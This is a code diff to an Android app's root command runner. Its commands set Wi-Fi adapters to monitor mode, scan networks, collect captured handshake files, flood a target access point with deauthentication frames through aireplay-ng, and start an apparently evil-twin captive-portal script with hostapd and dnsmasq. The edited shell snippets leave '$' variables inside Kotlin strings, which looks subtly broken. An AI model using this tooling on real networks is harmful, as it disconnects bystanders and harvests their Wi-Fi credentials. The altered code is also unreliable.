@@ -25,22 +25,19 @@ object RootRunner {
         )
         val parsed = out.lineSequence()
             .flatMap { it.split(Regex("\\s+")).asSequence() }
-            .map { it.trim() }
-            .filter { it.isNotEmpty() && it != "lo" }
-            .distinct()
-            .sorted()
-            .toList()
+            .map { it.trim() }.filter { it.isNotEmpty() && it != "lo" }
+            .distinct().sorted().toList()
         return if (parsed.isEmpty()) listOf("wlan0", "wlan1") else parsed
     }
 
     fun listHandshakes(): List<String> {
         val cmd = """
             for d in /root/hs /host/captured /sdcard/Download /data/local/tmp/captiv_oss; do
-                if [ -d "${'$'}d" ]; then
-                    find "${'$'}d" -maxdepth 2 -type f \( -iname '*.cap' -o -iname '*.pcap' -o -iname '*.pcapng' -o -iname '*.22000' -o -iname '*.hccapx' \) 2>/dev/null
+                if [ -d "$d" ]; then
+                    find "$d" -maxdepth 2 -type f \( -iname '*.cap' -o -iname '*.pcap' -o -iname '*.pcapng' -o -iname '*.22000' -o -iname '*.hccapx' \) 2>/dev/null
                 fi
             done | sort -u | head -n 40
-        """.trimIndent().replace("$", "\\$")
+        """.trimIndent()
         return execRoot(cmd).lineSequence().map { it.trim() }.filter { it.isNotEmpty() }.toList()
     }
 
@@ -48,26 +45,26 @@ object RootRunner {
         val safeIface = iface.replace(Regex("[^a-zA-Z0-9_-]"), "")
         val safeChan = channel.replace(Regex("[^0-9]"), "").ifBlank { "6" }
         val cmd = """
-            IW=$(command -v iw || [ -x $KALI_CHROOT/usr/sbin/iw ] && echo $KALI_CHROOT/usr/sbin/iw || [ -x $KALI_CHROOT/sbin/iw ] && echo $KALI_CHROOT/sbin/iw)
-            IP=$(command -v ip || echo /system/bin/ip)
-            if [ -z "$IW" ]; then echo "iw not found"; exit 1; fi
-            "$IP" link set "$safeIface" down 2>/dev/null || true
-            "$IW" dev "$safeIface" set type monitor 2>&1 || true
-            "$IP" link set "$safeIface" up 2>&1 || true
-            "$IW" dev "$safeIface" set channel "$safeChan" 2>&1 || true
-            "$IW" dev "$safeIface" info 2>&1
-        """.trimIndent().replace("$", "\\$")
+            IW_BIN=$(command -v iw || [ -x $KALI_CHROOT/usr/sbin/iw ] && echo $KALI_CHROOT/usr/sbin/iw || [ -x $KALI_CHROOT/sbin/iw ] && echo $KALI_CHROOT/sbin/iw)
+            IP_BIN=$(command -v ip || echo /system/bin/ip)
+            if [ -z "$IW_BIN" ]; then echo "iw not found"; exit 1; fi
+            "$IP_BIN" link set "$safeIface" down 2>/dev/null || true
+            "$IW_BIN" dev "$safeIface" set type monitor 2>&1 || true
+            "$IP_BIN" link set "$safeIface" up 2>&1 || true
+            "$IW_BIN" dev "$safeIface" set channel "$safeChan" 2>&1 || true
+            "$IW_BIN" dev "$safeIface" info 2>&1
+        """.trimIndent()
         return execRoot(cmd)
     }
 
     fun scanNetworks(iface: String): List<ScannedNetwork> {
         val safeIface = iface.replace(Regex("[^a-zA-Z0-9_-]"), "")
         val cmd = """
-            IW=$(command -v iw || [ -x $KALI_CHROOT/usr/sbin/iw ] && echo $KALI_CHROOT/usr/sbin/iw || [ -x $KALI_CHROOT/sbin/iw ] && echo $KALI_CHROOT/sbin/iw)
-            IP=$(command -v ip || echo /system/bin/ip)
-            if [ -n "$IW" ]; then
-                "$IP" link set "$safeIface" up 2>/dev/null || true
-                "$IW" dev "$safeIface" scan 2>/dev/null | awk '
+            IW_BIN=$(command -v iw || [ -x $KALI_CHROOT/usr/sbin/iw ] && echo $KALI_CHROOT/usr/sbin/iw || [ -x $KALI_CHROOT/sbin/iw ] && echo $KALI_CHROOT/sbin/iw)
+            IP_BIN=$(command -v ip || echo /system/bin/ip)
+            if [ -n "$IW_BIN" ]; then
+                "$IP_BIN" link set "$safeIface" up 2>/dev/null || true
+                "$IW_BIN" dev "$safeIface" scan 2>/dev/null | awk '
                     /^BSS / {
                         if (bssid != "") {
                             ch = (freq >= 2412 && freq <= 2472) ? (freq - 2407) / 5 : (freq == 2484 ? 14 : (freq >= 5170 ? (freq - 5000) / 5 : 6))
@@ -91,25 +88,18 @@ object RootRunner {
                     }
                 '
             fi
-        """.trimIndent().replace("$", "\\$")
+        """.trimIndent()
         val raw = execRoot(cmd)
-        return raw.lineSequence()
-            .mapNotNull { line ->
-                val parts = line.split("|")
-                if (parts.size >= 4) {
-                    ScannedNetwork(
-                        ssid = parts[0].trim(),
-                        bssid = parts[1].trim().uppercase(),
-                        channel = parts[2].trim(),
-                        signal = parts[3].trim(),
-                        security = parts.getOrElse(4) { "Open" }.trim(),
-                        clients = parts.getOrElse(5) { "0" }.trim().toIntOrNull() ?: 0
-                    )
-                } else null
-            }
-            .distinctBy { "${it.bssid}|${it.channel}" }
-            .sortedByDescending { it.signal.substringBefore(" ").toDoubleOrNull() ?: -999.0 }
-            .toList()
+        return raw.lineSequence().mapNotNull { line ->
+            val parts = line.split("|")
+            if (parts.size >= 4) ScannedNetwork(
+                ssid = parts[0].trim(), bssid = parts[1].trim().uppercase(),
+                channel = parts[2].trim(), signal = parts[3].trim(),
+                security = parts.getOrElse(4) { "Open" }.trim(),
+                clients = parts.getOrElse(5) { "0" }.trim().toIntOrNull() ?: 0
+            ) else null
+        }.distinctBy { "${it.bssid}|${it.channel}" }
+         .sortedByDescending { it.signal.substringBefore(" ").toDoubleOrNull() ?: -999.0 }.toList()
     }
 
     fun startDeauth(iface: String, bssid: String, channel: String): String {
@@ -120,71 +110,55 @@ object RootRunner {
         val monIf = "${safeIface}mon"
         val cmd = """
             mkdir -p '$WORK_DIR'
-            IW=$(command -v iw || [ -x $KALI_CHROOT/usr/sbin/iw ] && echo $KALI_CHROOT/usr/sbin/iw || [ -x $KALI_CHROOT/sbin/iw ] && echo $KALI_CHROOT/sbin/iw)
-            IP=$(command -v ip || echo /system/bin/ip)
-            AIREPLAY=$(command -v aireplay-ng || [ -x $KALI_CHROOT/usr/sbin/aireplay-ng ] && echo $KALI_CHROOT/usr/sbin/aireplay-ng || [ -x $KALI_CHROOT/usr/bin/aireplay-ng ] && echo $KALI_CHROOT/usr/bin/aireplay-ng)
-            if [ -z "$AIREPLAY" ]; then echo "aireplay-ng not found"; exit 1; fi
-            "$IW" dev "$monIf" del 2>/dev/null || true
-            if "$IW" dev "$safeIface" interface add "$monIf" type monitor 2>/dev/null; then
-                MON="$monIf"
-            else
-                MON="$safeIface"
-                "$IP" link set "$MON" down 2>/dev/null || true
-                "$IW" dev "$MON" set type monitor 2>/dev/null || true
-            fi
-            "$IP" link set "$MON" up 2>/dev/null || true
-            "$IW" dev "$MON" set channel "$safeChan" 2>/dev/null || true
-            if [ -f '$DEAUTH_PID_PATH' ]; then kill -TERM "$(cat '$DEAUTH_PID_PATH')" 2>/dev/null || true; fi
-            nohup "$AIREPLAY" --deauth 0 -a "$safeBssid" --ignore-negative-one "$MON" >> '$LOG_PATH' 2>&1 &
+            IW_BIN=$(command -v iw || [ -x $KALI_CHROOT/usr/sbin/iw ] && echo $KALI_CHROOT/usr/sbin/iw || [ -x $KALI_CHROOT/sbin/iw ] && echo $KALI_CHROOT/sbin/iw)
+            IP_BIN=$(command -v ip || echo /system/bin/ip)
+            AIREPLAY_BIN=$(command -v aireplay-ng || [ -x $KALI_CHROOT/usr/sbin/aireplay-ng ] && echo $KALI_CHROOT/usr/sbin/aireplay-ng || [ -x $KALI_CHROOT/usr/bin/aireplay-ng ] && echo $KALI_CHROOT/usr/bin/aireplay-ng)
+            if [ -z "$AIREPLAY_BIN" ]; then echo "aireplay-ng not found"; exit 1; fi
+            "$IW_BIN" dev "$monIf" del 2>/dev/null || true
+            if "$IW_BIN" dev "$safeIface" interface add "$monIf" type monitor 2>/dev/null; then MON_IF="$monIf"; else MON_IF="$safeIface"; "$IP_BIN" link set "$MON_IF" down 2>/dev/null || true; "$IW_BIN" dev "$MON_IF" set type monitor 2>/dev/null || true; fi
+            "$IP_BIN" link set "$MON_IF" up 2>/dev/null || true
+            "$IW_BIN" dev "$MON_IF" set channel "$safeChan" 2>/dev/null || true
+            if [ -f '$DEAUTH_PID_PATH' ]; then kill -TERM $(cat '$DEAUTH_PID_PATH') 2>/dev/null || true; fi
+            nohup "$AIREPLAY_BIN" --deauth 0 -a "$safeBssid" --ignore-negative-one "$MON_IF" >> '$LOG_PATH' 2>&1 &
             echo $! > '$DEAUTH_PID_PATH'
-            echo "DEAUTH RUNNING on $MON -> $safeBssid (CH $safeChan)"
-        """.trimIndent().replace("$", "\\$")
+            echo "DEAUTH RUNNING on $MON_IF -> $safeBssid (CH $safeChan)"
+        """.trimIndent()
         return execRoot(cmd)
     }
 
     fun stopDeauth(): String = execRoot(
-        "if [ -f $DEAUTH_PID_PATH ]; then kill -TERM \"\$(cat $DEAUTH_PID_PATH)\" 2>/dev/null || true; rm -f $DEAUTH_PID_PATH; fi; pkill -f aireplay-ng 2>/dev/null || true; echo \"DEAUTH STOPPED\""
+        "if [ -f $DEAUTH_PID_PATH ]; then kill -TERM \"$(cat $DEAUTH_PID_PATH)\" 2>/dev/null || true; rm -f $DEAUTH_PID_PATH; fi; pkill -f aireplay-ng 2>/dev/null || true; echo \"DEAUTH STOPPED\""
     )
 
     fun startService(
-        iface: String,
-        template: String,
-        ssid: String,
-        channel: String,
-        handshakePath: String,
-        enableInject: Boolean,
-        bssid: String = "",
-        enableDeauth: Boolean = false
+        iface: String, template: String, ssid: String, channel: String,
+        handshakePath: String, enableInject: Boolean, bssid: String = "", enableDeauth: Boolean = false
     ): String {
         val hsArg = if (handshakePath.isNotBlank()) " --handshake '${esc(handshakePath)}'" else ""
         val bssidArg = if (bssid.isNotBlank()) " --bssid '${esc(bssid.uppercase())}'" else ""
         val injArg = if (enableInject || enableDeauth) " --inject" else ""
         val deauthArg = if (enableDeauth && bssid.isNotBlank()) " --deauth" else ""
         val pyArgs = "'${esc(SCRIPT_PATH)}' --non-interactive --iface '${esc(iface)}' --template '${esc(template)}' --ssid '${esc(ssid)}' --channel '${esc(channel)}'$bssidArg$hsArg$injArg$deauthArg"
-
         val cmd = """
             mkdir -p '$WORK_DIR' && : > '$LOG_PATH'
-            PY=""
+            PY_BIN=""
             for p in $KALI_CHROOT/usr/bin/python3 /usr/bin/python3 /system/bin/python3 /data/adb/magisk/busybox; do
-                if [ -x "$p" ]; then PY="$p"; break; fi
+                if [ -x "$p" ]; then PY_BIN="$p"; break; fi
             done
-            if [ -z "$PY" ]; then
-                echo "python3 binary not found in su PATH or chroot" > '$LOG_PATH'
-                exit 1
-            fi
-            if [ -d '$KALI_CHROOT/usr/bin' ] && [ "$PY" = "$KALI_CHROOT/usr/bin/python3" ]; then
+            if [ -z "$PY_BIN" ]; then echo "python3 binary not found in su PATH or chroot" > '$LOG_PATH'; exit 1; fi
+            if [ -d '$KALI_CHROOT/usr/bin' ] && [ "$PY_BIN" = "$KALI_CHROOT/usr/bin/python3" ]; then
                 nohup chroot '$KALI_CHROOT' /usr/bin/env PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin python3 $pyArgs >> '$LOG_PATH' 2>&1 &
             else
                 export PATH=$KALI_CHROOT/usr/bin:/system/bin:/system/xbin:$PATH
-                nohup "$PY" $pyArgs >> '$LOG_PATH' 2>&1 &
+                nohup "$PY_BIN" $pyArgs >> '$LOG_PATH' 2>&1 &
             fi
             echo $! > '$PID_PATH'
-        """.trimIndent().replace("$", "\\$")
+        """.trimIndent()
         return execRoot(cmd)
     }
 
     fun stopService(): String = execRoot(
-        "if [ -f $PID_PATH ]; then kill -TERM \"\$(cat $PID_PATH)\" 2>/dev/null || true; fi; if [ -f $DEAUTH_PID_PATH ]; then kill -TERM \"\$(cat $DEAUTH_PID_PATH)\" 2>/dev/null || true; fi; pkill -f aireplay-ng 2>/dev/null || true; pkill -f portal_lab.py 2>/dev/null || true; pkill -f hostapd 2>/dev/null || true; pkill -f dnsmasq 2>/dev/null || true"
+        "if [ -f $PID_PATH ]; then kill -TERM \"$(cat $PID_PATH)\" 2>/dev/null || true; fi; if [ -f $DEAUTH_PID_PATH ]; then kill -TERM \"$(cat $DEAUTH_PID_PATH)\" 2>/dev/null || true; fi; pkill -f aireplay-ng 2>/dev/null || true; pkill -f portal_lab.py 2>/dev/null || true; pkill -f hostapd 2>/dev/null || true; pkill -f dnsmasq 2>/dev/null || true"
     )
 
     fun readLogsTail(lines: Int = 80): String {
@@ -197,7 +171,5 @@ object RootRunner {
         val out = proc.inputStream.bufferedReader().readText()
         proc.waitFor()
         out.trim()
-    } catch (e: Exception) {
-        "Root error: ${e.message}"
-    }
+    } catch (e: Exception) { "Root error: ${e.message}" }
 }
